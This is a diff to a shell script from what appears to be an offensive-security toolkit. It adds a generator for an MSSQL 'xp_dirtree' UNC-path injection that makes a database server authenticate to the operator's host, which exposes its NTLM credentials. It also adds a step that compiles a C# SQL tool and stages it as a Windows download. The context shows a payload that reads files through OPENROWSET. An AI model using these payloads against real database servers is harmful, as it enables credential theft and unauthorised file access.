@@ -517,3 +517,24 @@ get_mssql_read_files() {
     echo "SELECT * FROM OPENROWSET( BULK '$file_path',SINGLE_CLOB) AS Contents;"
 
 }
+
+get_mssql_unc_path_injection() {
+    unc_path="\\\\$host_ip\\test"
+    echo "EXEC master..xp_dirtree \"$unc_path\";"
+}
+
+compile_sql_program() {
+    if [[ -z "$sql_src_dir" ]]; then
+        sql_src_dir="SQL"
+    fi
+    if [[ -d $sql_src_dir ]]; then
+        rm -rf "$sql_src_dir"
+    fi
+    cp -rf $SCRIPTDIR/../cs/SQL "$sql_src_dir"
+    if [[ ! -f "$sql_src_dir/$sql_src_dir.csproj" ]]; then
+        cp "$sql_src_dir/SQL.csproj" "$sql_src_dir/$sql_src_dir.csproj"
+    fi
+    build_dotnet "$sql_src_dir"
+    unzip -o "$target_zip_file"
+    generate_windows_download "$target_build_dir/$sql_src_dir.exe" "$sql_src_dir.exe"
+}
